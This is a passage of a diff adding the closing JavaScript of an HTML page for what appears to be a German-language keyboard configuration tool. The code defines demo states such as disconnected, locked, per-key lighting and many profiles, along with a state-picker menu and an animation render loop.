+function grundzustand() { neuKarte(); Object.assign(Z, { verbunden: true, entsperrt: true, ebene: 0, gewaehlt: new Set([POS.get("S")]), undo: [], redo: [], schreibt: false, abbruch: null, bestaetigt: 0, test: null, lichtart: "effekt", einzelAn: false, viele: false, blick: null, profil: 0, belegtab: "Zeichen" }); Z.wartet.clear(); LOG.length = 0; logNr = folge = frage = logT = 0; PF.wahl = null; }
+const ZUSTAENDE = {
+  normal: ["Alles in Ordnung", 1, () => { setzeBeispiel(); verlauf(); }], getrennt: ["Nicht verbunden", 0, () => { Z.verbunden = Z.entsperrt = false; setzeBeispiel(); }], gesperrt: ["Gesperrt", 0, () => { Z.entsperrt = false; verlauf(); }],
+  abbruch: ["Abbruch beim Schreiben", 1, () => { setzeBeispiel(); verlauf(); versatz = 18 * 3600 + 42 * 60 + 40.12; brichAb(); versatz = null; }],
+  herde: ["23 Änderungen", 1, () => { verlauf(); setzeBeispiel(); GRUPPEN["F-Reihe"].forEach((p, i) => { if (!Z.wartet.has("0:" + p)) Z.wartet.set("0:" + p, i % 2 ? MEDIEN[i % 8] : FN[p]); }); pos("U", "I", "O", "J", "K").forEach((p, i) => Z.wartet.set("1:" + p, kp(["7", "8", "9", "4", "5"][i], 0x59 + i, null, "Ziffernblock " + ["7", "8", "9", "4", "5"][i]))); }],
+  einzel: ["Einzelne Tasten leuchten", 2, () => { setzeBeispiel(); verlauf(); Z.lichtart = "einzel"; Z.einzel = new Map([...pos(..."WASD").map((i) => [i, "#f7a3dc"]), ...GRUPPEN.Pfeile.map((i) => [i, "#5fd0c8"]), ...pos("Q", "E", "R", "F").map((i) => [i, "#e9b852"]), ...GRUPPEN.Zahlen.slice(0, 5).map((i) => [i, "#5c8dff"])]); Z.lichtwahl = new Set(GRUPPEN.Zahlen.slice(5)); sendeEinzel(); }],
+  viele: ["30 Profile, lange Namen", 4, () => { setzeBeispiel(); verlauf(); Z.viele = true; Z.blick = 6; }], datei: ["Datei laden", 4, () => { setzeBeispiel(); verlauf(); setTimeout(oeffneDatei); }], makros: ["Makros", 3, () => { setzeBeispiel(); verlauf(); }],
+};
+function zustand(k) { document.querySelectorAll("dialog[open]").forEach((d) => d.close()); grundzustand(); const [, s, tu] = ZUSTAENDE[k]; tu(); geheZu(s); if (k === "viele") { Z.blick = 6; maleProfile(); } maleLog(); }
+$("#zustaende").append(...Object.entries(ZUSTAENDE).map(([k, [n]]) => h("button", { onclick: () => { $("#zustaende").hidePopover(); zustand(k); } }, n)));
+$("#zustaende").addEventListener("beforetoggle", () => { const r = $("#entwurfknopf").getBoundingClientRect(); $("#zustaende").style.top = r.bottom + 6 + "px"; $("#zustaende").style.right = innerWidth - r.right + "px"; });
+$("#suchknopf").append(ico("suche")); $("#suchknopf").onclick = suche;
+
+function male() { [maleAnschluss, maleTasten, maleLichtseite, maleMakros, maleProfile][Z.seite](); const n = [Z.seite - 1, Z.seite + 1].filter((i) => i >= 0 && i < 5); n.forEach((i) => [maleAnschluss, maleTasten, maleLichtseite, maleMakros, maleProfile][i]()); maleWeide(); kapsel(); }
+function takt(t) { requestAnimationFrame(takt); if (document.hidden || t - bildzeit < 50) return; bildzeit = t; tippe *= .985; maleLicht(stillt ?? (ruhig.matches && !REAGIERT.has(Z.licht.effekt) ? 3 : t / 1000)); }
+zustand(ZUSTAENDE[location.hash.slice(1)] ? location.hash.slice(1) : "normal"); requestAnimationFrame(takt);
+</script>
+</body>
+</html>
